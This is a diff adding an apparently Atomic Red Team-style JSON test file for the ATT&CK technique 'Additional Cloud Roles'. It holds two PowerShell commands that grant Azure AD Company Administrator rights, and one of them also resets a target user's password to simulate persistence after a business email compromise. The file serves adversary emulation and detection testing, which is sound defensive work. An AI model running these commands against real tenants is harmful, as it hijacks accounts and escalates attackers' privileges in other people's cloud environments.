@@ -1,0 +1,19 @@
+{
+  "ID": "T1098.003",
+  "Title": "Account Manipulation: Additional Cloud Roles",
+  "Description": "Adversaries assign additional administrative or privileged roles to compromised or controlled cloud accounts (e.g., Azure AD/M365 roles) to escalate privileges and maintain persistent access to the environment.",
+  "atomic_tests": [
+    {
+      "title": "Azure AD - Add Company Administrator Role to a user",
+      "auto_generated_guid": "4d77f913-56f5-4a14-b4b1-bf7bb24298ad",
+      "description": "Adds an existing Azure AD user account to the Company Administrator role using the MSOnline PowerShell module.",
+      "command": "Import-Module MSOnline\n$Password = ConvertTo-SecureString -String \"#{password}\" -AsPlainText -Force\n$Credential = New-Object -TypeName System.Management.Automation.PSCredential -ArgumentList \"#{username}\", $Password\nConnect-MsolService -Credential $Credential\nAdd-MsolRoleMember -RoleName \"Company Administrator\" -RoleMemberEmailAddress \"#{target_user}\"\n"
+    },
+    {
+      "title": "Simulate - Post BEC persistence via user password reset followed by user added to company administrator role",
+      "auto_generated_guid": "14f3af20-61f1-45b8-ad31-4637815f3f44",
+      "description": "Resets a target user's password via AzureAD and then adds that user to the Company Administrator and Global Reader roles via MSOnline, simulating post-BEC persistence.",
+      "command": "Import-Module MSOnline\nImport-Module AzureAD\n$password = ConvertTo-SecureString -String \"#{auth_password}\" -AsPlainText -Force\n$credential = New-Object -TypeName System.Management.Automation.PSCredential -ArgumentList \"#{auth_username}\", $password\n$targetsecurepw = ConvertTo-SecureString -String \"#{target_password}\" -AsPlainText -Force\nConnect-MsolService -Credential $credential -ErrorAction:SilentlyContinue\nConnect-AzureAD -Credential $credential -ErrorAction:SilentlyContinue\n\n#Saving the ObjectId of the target_user into a variable\n$target_objid = Get-AzureADUser -filter \"userPrincipalName eq '#{target_user}'\" | Select-Object -ExpandProperty ObjectId\n\n#Reset the password of the target_user\nSet-AzureADUserPassword -ObjectId  $target_objid -Password $targetsecurepw -ErrorAction:SilentlyContinue\n\n#Adding target_user\nAdd-MsolRoleMember -RoleName \"Company Administrator\" -RoleMemberEmailAddress \"#{target_user}\"\nAdd-MsolRoleMember -RoleName \"Global Reader\" -RoleMemberEmailAddress \"#{target_user}\"\n"
+    }
+  ]
+}
